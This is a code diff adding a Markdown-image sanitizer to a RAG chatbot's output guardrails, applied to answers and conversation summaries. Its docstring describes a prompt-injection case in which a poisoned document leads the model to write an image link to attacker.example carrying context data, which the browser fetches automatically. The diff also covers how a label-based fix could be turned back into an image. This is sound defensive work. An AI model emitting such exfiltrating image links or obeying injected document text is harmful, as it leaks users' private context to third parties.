@@ -10,6 +10,14 @@ _logger = get_logger("guardrails.output")
 # so removing a marker does not leave a dangling space ("... k=60 ." )
 _CITATION_PATTERN = re.compile(r"[ \t]*\[(\d+)\]")
 
+# A "!" at the very end of some text, optionally followed by citation markers. The next
+# characters decide whether it opens an image, so rag.py must not flush past it.
+#
+# The markers matter because they may be about to be deleted: "! [9]" is shown as "!", and a
+# following "[x](url)" would then sit right against it. Built from _CITATION_PATTERN so the two
+# cannot disagree about what a marker is. \Z and not $, which also matches before a newline.
+IMAGE_OPENER_IN_FLIGHT = re.compile(rf"!(?:{_CITATION_PATTERN.pattern})*\Z")
+
 
 def validate_output(generation_response: GenerationResponse) -> GenerationResponse | None:
     response = _check_empty_response(generation_response)
@@ -18,6 +26,9 @@ def validate_output(generation_response: GenerationResponse) -> GenerationRespon
 
     # Sanitizer, not a validator: repairs the answer in place, never rejects it.
     _strip_unverified_citations(generation_response)
+
+    # Also a sanitizer, and it must come second - see strip_images.
+    _strip_images(generation_response)
 
     _observe_citation_presence(generation_response)
 
@@ -135,6 +146,47 @@ def _strip_unverified_citations(generation_response: GenerationResponse) -> None
         generation_response.sources,
     )
 
+
+def strip_images(text: str | None) -> str | None:
+    """Break every "![" so that no Markdown image can be rendered.
+
+    An image is an OUTBOUND REQUEST. The browser fetches its address as soon as the answer is
+    drawn, with no click, so a poisoned document that gets the model to write
+    ![x](https://attacker.example/?d=<something from the context>) has sent that data out.
+
+    Pure: text in, text out. Every Markdown image form - inline, reference, shortcut - starts
+    with "![", so breaking that pair covers all of them without parsing Markdown or URLs.
+
+    A SPACE, NOT A LABEL. Replacing "![" with something like "[image removed] [" can be turned
+    back into an image: "!![" becomes "![image removed] [", and an answer that also defines
+    "[image removed]: https://..." has rebuilt one. "! [" cannot contain "![" whatever
+    surrounds it. It also leaves code such as `vec![1, 2]` or `if (![1].includes(x))` valid.
+
+    RUN THIS LAST. strip_unverified_citations DELETES text, and deleting can create the pair:
+    "! [9][x](url)" is harmless until the invented [9] is removed, and is an image afterwards.
+    """
+    if not text:
+        return text
+
+    return text.replace("![", "! [")
+
+
+def _strip_images(generation_response: GenerationResponse) -> None:
+    """Adapter: applies strip_images to a GenerationResponse, in place, and reports it.
+
+    The event lives here and not in strip_images because the streaming path calls that once
+    per flush and then validate_output runs over the whole answer: logging in both places
+    would count every image twice. An answer carrying an image is worth seeing in the trace -
+    nothing in the prompt asks for one. The count is logged, never the address.
+    """
+    images = (generation_response.answer or "").count("![")
+
+    generation_response.answer = strip_images(generation_response.answer)
+
+    if images:
+        log_event(_logger, "images.neutralised", images=images)
+
+
 # --------------------------------------------------
 # Conversation summary (PR-13)
 # --------------------------------------------------
@@ -149,7 +201,7 @@ def _strip_unverified_citations(generation_response: GenerationResponse) -> None
 
 
 def sanitize_summary(summary: str | None) -> str | None:
-    """Strip citation markers from a summary.
+    """Strip citation markers from a summary, and break any image in it.
 
     Citation labels are REQUEST-scoped by design (PR-11b): [1] means whatever chunk was
     labelled 1 for one prompt. A summary outlives its request, so a marker that leaked
@@ -157,11 +209,14 @@ def sanitize_summary(summary: str | None) -> str | None:
     which is exactly the failure mode CitedSource's materialized mapping exists to prevent.
 
     Reuses _CITATION_PATTERN with no valid labels, i.e. remove every marker.
+
+    Images are broken for the same reason as in an answer: the sidebar shows this text with
+    st.caption, which renders Markdown.
     """
     if not summary:
         return summary
 
-    return _CITATION_PATTERN.sub("", summary)
+    return strip_images(_CITATION_PATTERN.sub("", summary))
 
 
 def validate_summary(summary: str | None) -> bool:
